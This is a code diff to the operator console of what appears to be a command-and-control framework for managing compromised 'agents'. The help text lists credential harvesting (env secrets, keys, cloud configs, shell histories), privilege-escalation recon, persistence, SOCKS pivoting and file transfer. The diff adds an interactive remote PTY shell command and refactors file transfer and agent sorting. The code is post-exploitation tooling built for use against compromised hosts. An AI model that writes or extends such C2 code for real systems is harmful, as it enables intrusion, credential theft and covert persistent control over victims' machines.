@@ -3,9 +3,6 @@ package op
 import (
 	"bufio"
 	"context"
-	"crypto/sha256"
-	"encoding/base64"
-	"encoding/hex"
 	"fmt"
 	"os"
 	"path/filepath"
@@ -25,8 +22,9 @@ sysinfo                            host, kernel, memory, interfaces, listen sock
 ps [filter]                        process list
 ls <path>                          directory listing
 cat <path>                         print a text file (binary is noted, not dumped)
-get <remote> [local]               download a file (sha256 verified)
-put <local> <remote> [--mode 0755] upload a file
+get <remote> [local]               download a file in chunks (sha256 verified)
+put <local> <remote> [--mode 0755] upload a file in chunks
+shell [program]                    interactive PTY shell (Ctrl-] detaches)
 rm [-r] <path>                     remove a file (or tree with -r)
 recon                              suid, caps, cron, writable paths, ssh, env secrets
 creds                              env secrets, keys, cloud configs, histories
@@ -224,6 +222,8 @@ func (s *session) dispatch(cmd, rest string, fields []string) error {
 		printResult(res)
 	case "persist":
 		return s.persist(rest)
+	case "shell":
+		return s.shell(rest, fields)
 	case "socks":
 		return s.socks(fields)
 	case "sleep":
@@ -275,7 +275,7 @@ func (s *session) showAgents() error {
 		fmt.Println("no agents yet")
 		return nil
 	}
-	sort.Slice(agents, func(i, j int) bool { return agents[i].Hostname < agents[j].Hostname })
+	sortAgents(agents)
 	fmt.Printf("%3s %-18s %-20s %-8s %-13s %-9s %-6s %s\n", "#", "ID", "HOST", "USER", "OS/ARCH", "LAST", "STATE", "Q")
 	for i, a := range agents {
 		state := "offline"
@@ -300,7 +300,7 @@ func (s *session) useAgent(sel string) error {
 	if err != nil {
 		return err
 	}
-	sort.Slice(agents, func(i, j int) bool { return agents[i].Hostname < agents[j].Hostname })
+	sortAgents(agents)
 	if len(agents) == 0 {
 		return fmt.Errorf("no agents connected")
 	}
@@ -315,6 +315,10 @@ func (s *session) useAgent(sel string) error {
 	}
 	var match []proto.AgentSummary
 	for _, a := range agents {
+		if a.ID == sel {
+			match = []proto.AgentSummary{a}
+			break
+		}
 		if strings.HasPrefix(a.ID, sel) {
 			match = append(match, a)
 		}
@@ -381,52 +385,6 @@ func printResult(res proto.Result) {
 			fmt.Println("[output truncated]")
 		}
 	}
-}
-
-func (s *session) getFile(remote, local string) error {
-	res, err := s.task("get", map[string]any{"path": remote}, 90*time.Second)
-	if err != nil {
-		return err
-	}
-	if res.Error != "" {
-		return fmt.Errorf("%s", res.Error)
-	}
-	b64 := proto.ArgString(res.Data, "data")
-	data, derr := base64.StdEncoding.DecodeString(b64)
-	if derr != nil {
-		return fmt.Errorf("bad base64 from agent")
-	}
-	sum := sha256.Sum256(data)
-	got := hex.EncodeToString(sum[:])
-	want := proto.ArgString(res.Data, "sha256")
-	if want != "" && want != got {
-		return fmt.Errorf("sha256 mismatch: local %s agent %s", got, want)
-	}
-	if err := os.WriteFile(local, data, 0o644); err != nil {
-		return err
-	}
-	fmt.Printf("saved %s (%d bytes, sha256 %s)\n", local, len(data), got[:16]+"...")
-	return nil
-}
-
-func (s *session) putFile(local, remote, mode string) error {
-	data, err := os.ReadFile(local)
-	if err != nil {
-		return err
-	}
-	if len(data) > 32<<20 {
-		return fmt.Errorf("file exceeds 32 MiB transfer cap")
-	}
-	args := map[string]any{
-		"path": remote, "data": base64.StdEncoding.EncodeToString(data),
-		"mode": mode, "name": filepath.Base(local),
-	}
-	res, err := s.task("put", args, 90*time.Second)
-	if err != nil {
-		return err
-	}
-	printResult(res)
-	return nil
 }
 
 func (s *session) persist(rest string) error {
@@ -500,4 +458,13 @@ func trunc(s string, n int) string {
 		return s
 	}
 	return s[:n-3] + "..."
+}
+
+func sortAgents(agents []proto.AgentSummary) {
+	sort.Slice(agents, func(i, j int) bool {
+		if agents[i].Hostname != agents[j].Hostname {
+			return agents[i].Hostname < agents[j].Hostname
+		}
+		return agents[i].ID < agents[j].ID
+	})
 }
